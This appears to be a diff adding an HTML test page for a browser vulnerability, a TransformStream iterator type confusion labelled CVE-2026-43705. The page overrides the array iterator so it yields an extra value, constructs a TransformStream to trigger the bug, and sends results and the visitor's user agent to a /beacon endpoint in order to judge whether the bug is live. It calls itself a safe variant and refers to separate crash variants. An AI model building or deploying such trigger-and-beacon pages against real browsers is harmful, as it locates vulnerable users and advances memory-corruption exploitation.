@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V953A CVE-2026-43705 safe liveness (A)</title>
+</head><body>
+<pre id="out">V953A - CVE-2026-43705 (TransformStream iterator type confusion, bug 314528 / commit 8fd92b1) SAFE liveness only.
+Runs variant 0 (over-yield, +1 extra value) ONLY — no crash variants. A-track, separate from B.</pre>
+<script>
+(function () {
+  "use strict";
+  var out = document.getElementById("out");
+  function say(s) { try { out.textContent += s + "\n"; } catch (e) {} }
+  var run = "r" + Date.now().toString(36) + "-" + Math.random().toString(36).slice(2, 8);
+  function beacon(stage, body) {
+    try {
+      var x = new XMLHttpRequest();
+      x.open("POST", "/beacon/V953A-" + stage + "/" + run, false);
+      x.setRequestHeader("Content-Type", "text/plain;charset=utf-8");
+      x.send(body || "");
+    } catch (e) {}
+  }
+  say("run=" + run);
+  say("UA=" + navigator.userAgent);
+  beacon("L", "loaded; ua=" + navigator.userAgent);
+
+  if (typeof TransformStream === "undefined") {
+    beacon("U", "TransformStream undefined");
+    say("UNSUPPORTED: TransformStream not a global");
+    return;
+  }
+
+  function iterOverYield() {
+    return function () {
+      var arr = this, i = 0;
+      var n = (arr.length === 3) ? 4 : arr.length;
+      return { next: function () {
+        if (i >= n) return { done: true };
+        var val = (i < arr.length) ? arr[i] : {};
+        i++;
+        return { value: val, done: false };
+      }};
+    };
+  }
+
+  beacon("A0", "start variant 0 (over-yield, SAFE)");
+  say("variant 0 (over-yield, SAFE) running...");
+  var threw = null;
+  var orig = Array.prototype[Symbol.iterator];
+  try {
+    Array.prototype[Symbol.iterator] = iterOverYield();
+    try {
+      var ts = new TransformStream();
+      try { var r = ts.readable, w = ts.writable; } catch (e2) {}
+    } catch (e) {
+      threw = (e && e.name) ? (e.name + '|' + String(e.message || '').slice(0, 120)) : String(e);
+    }
+  } catch (e3) {
+    threw = threw || ((e3 && e3.name) ? (e3.name + '|' + String(e3.message || '').slice(0, 120)) : String(e3));
+  } finally {
+    Array.prototype[Symbol.iterator] = orig;
+  }
+  beacon("B0", "survived; ctorThrew=" + (threw || "none"));
+  say("variant 0 SURVIVED ctorThrew=" + (threw || "none"));
+  say("verdict: B0 ctorThrew=none => BUG LIVE (safe proof). ctorThrew=TypeError => fix/guard marker.");
+  beacon("DONE", "ctorThrew=" + (threw || "none"));
+})();
+</script></body></html>
